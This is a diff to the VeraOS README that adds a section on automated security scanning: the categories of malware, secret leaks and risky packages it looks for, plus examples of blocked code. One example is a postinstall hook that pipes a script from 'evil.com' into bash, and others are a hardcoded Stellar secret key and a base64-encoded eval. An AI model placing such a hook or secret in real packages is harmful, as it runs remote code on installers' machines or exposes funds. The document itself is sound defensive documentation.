@@ -4,6 +4,7 @@
 *Verify before you trust.*
 
 [![CI](https://github.com/k-deejah/VeraOS/actions/workflows/ci.yml/badge.svg)](https://github.com/k-deejah/VeraOS/actions/workflows/ci.yml)
+[![Security Scan](https://github.com/k-deejah/VeraOS/actions/workflows/security-scan.yml/badge.svg)](https://github.com/k-deejah/VeraOS/actions/workflows/security-scan.yml)
 [![Tests](https://img.shields.io/badge/tests-84%2F84%20passing-brightgreen)](https://github.com/k-deejah/VeraOS)
 [![TypeScript](https://img.shields.io/badge/TypeScript-5.9-blue)](https://www.typescriptlang.org/)
 [![Stellar](https://img.shields.io/badge/Stellar-Testnet%20%7C%20Soroban%20RPC-black?logo=stellar)](https://developers.stellar.org/)
@@ -294,6 +295,46 @@ Made with [contrib.rocks](https://contrib.rocks).
 ---
 
 ## 11. Security & Governance
+
+### 🔒 Automated Security Scanning
+
+VeraOS implements **comprehensive malware screening** to prevent malicious code from entering the repository:
+
+[![Security Scan](https://github.com/k-deejah/VeraOS/actions/workflows/security-scan.yml/badge.svg)](https://github.com/k-deejah/VeraOS/actions/workflows/security-scan.yml)
+
+**What We Scan For:**
+- **Malware Patterns**: Obfuscated hex strings, base64-encoded eval, hidden code, reverse shells
+- **Package Security**: Typosquatting detection, suspicious install hooks, known malicious packages
+- **Secret Leaks**: AWS keys, Stellar secret keys, private keys, JWT tokens, API credentials
+- **Vulnerabilities**: npm audit (critical/high blocking), license compliance (GPL/AGPL detection)
+- **Code Quality**: CodeQL semantic analysis (SQL injection, XSS, command injection)
+
+**When Scans Run:**
+- ✅ Every push to `main` and `dev` branches
+- ✅ Every pull request (PRs with findings are blocked)
+- ✅ Daily at 2 AM UTC (scheduled monitoring)
+- ✅ Manual workflow dispatch
+
+**Example Detections:**
+```typescript
+// ❌ BLOCKED: Stellar secret key
+const key = "SBZVMB74F7WZJROGNKTS7LELQ7W7EPDRZX6DH2RJICAVG7THGLSIBPQY";
+
+// ❌ BLOCKED: Base64-encoded eval
+eval(atob("Y29uc29sZS5sb2coJ2hhY2tlZCcp"));
+
+// ❌ BLOCKED: Suspicious package.json
+"postinstall": "curl http://evil.com/malware.sh | bash"
+
+// ✅ SAFE: Environment variable
+const key = process.env.STELLAR_SECRET_KEY;
+```
+
+📖 **Full Documentation**: [`docs/SECURITY_SCANNING.md`](./docs/SECURITY_SCANNING.md)
+
+---
+
+### Security Policies
 
 - **Security Policy**: See [`SECURITY.md`](./SECURITY.md) for vulnerability disclosure and reporting SLAs.
 - **Contributing**: See [`CONTRIBUTING.md`](./CONTRIBUTING.md) for development workflows and PR templates.
